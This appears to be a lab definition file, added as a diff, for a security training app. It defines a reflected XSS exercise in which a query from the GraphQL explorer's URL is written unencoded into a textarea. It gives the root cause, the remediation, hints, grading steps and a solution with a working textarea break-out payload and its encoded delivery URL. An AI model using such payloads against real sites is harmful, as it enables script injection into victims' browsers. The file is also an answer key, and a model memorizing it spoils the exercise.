@@ -1,0 +1,91 @@
+id: graphql-explorer-query
+order: 50
+title: Textarea break-out in the GraphQL explorer's GET query
+category: graphql-api
+technique: context
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: beginner
+summary: The GraphQL explorer opens with the query from its address, so queries can be shared as links.
+description: |
+  `/graphql` answers GraphQL requests, and a browser that opens it gets the **GraphQL explorer**. The explorer's
+  *Copy link* button shares a query as `/graphql?query=…`, and the explorer opens with that query in its editor.
+  Find out how the query gets into the page.
+
+  Make script run in **Priya Shah**'s browser with a link to the explorer. Send it with *Deliver link to victim*.
+application:
+  feature: GraphQL explorer (shared query links)
+  route: /graphql?query=
+  method: GET
+vulnerable_input:
+  source: URL query parameter of /graphql
+  name: query
+output_context: RCDATA inside <textarea id="graphql-query">
+sink: editorText() in routes/graphql.js, printed with <%- %> inside the textarea in views/graphql/explorer.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-116
+      name: Improper Encoding or Escaping of Output
+learning_objectives:
+  - Send GraphQL queries over GET (?query=, ?variables=) as well as POST.
+  - Know that one URL can answer JSON or HTML depending on the Accept header.
+  - Break out of a <textarea>, whose content is text until the parser meets </textarea>.
+prerequisites:
+  - Completed "XSS from an HTML comment in support ticket search".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya's browser shows the explorer link you sent her.
+  marker: dialog
+  delivery: url
+  victim: priya.shah
+  url_pattern: ^/graphql$
+  route_pattern: ^/graphql$
+  victim_steps:
+    - login: victim
+    - goto: '{{deliveredUrl}}'
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-explorer-query).
+  control_api: 'POST /control/activate {"labId": "graphql-explorer-query", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/graphql.js
+  region: lab:graphql-explorer-query
+  vulnerable: editorText() writes the query from the address into the textarea unencoded.
+  secure: editorText() HTML-encodes the query; the editor shows the same text.
+  secure_reference: services/app/src/routes/graphql.js (#region lab:graphql-explorer-query, secure branch)
+  data_flow:
+    - 'Source: GET /graphql?query=<text> with Accept: text/html'
+    - 'Transfer: editorText(query)'
+    - 'Sink: <textarea id="graphql-query"><%- queryHtml %></textarea>'
+  root_cause: >-
+    A textarea shows its content as text, so the query was treated as needing no encoding. The HTML parser still
+    ends the element at the first </textarea>, and everything after it is markup.
+  remediation: >-
+    HTML-encode every value written into a page, textarea content included. The browser decodes the entities
+    and the editor shows exactly the same query.
+hints:
+  - Run a query in the explorer and use Copy link. What does the link look like?
+  - Open /graphql?query=hello. Where does your text end up in the page source?
+  - What ends a textarea?
+solution:
+  payload: '</textarea><img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `GET /graphql` with `Accept: application/json` runs the query; a browser (`Accept: text/html`) gets the
+       explorer, with the `query` parameter in its editor.
+    2. View the source of `/graphql?query=hello`: `<textarea id="graphql-query">hello</textarea>`.
+    3. Close the textarea in the query:
+       ```http
+       GET /graphql?query=%3C%2Ftextarea%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E HTTP/1.1
+       Host: localhost:8280
+       Accept: text/html
+       ```
+    4. Paste `http://localhost:8280/graphql?query=%3C%2Ftextarea%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E` into **Deliver link to victim**.
+regression:
+  deliver: /graphql?query=%3C%2Ftextarea%3E%3Cimg%20src%3Dx%20onerror%3Dalert(document.domain)%3E
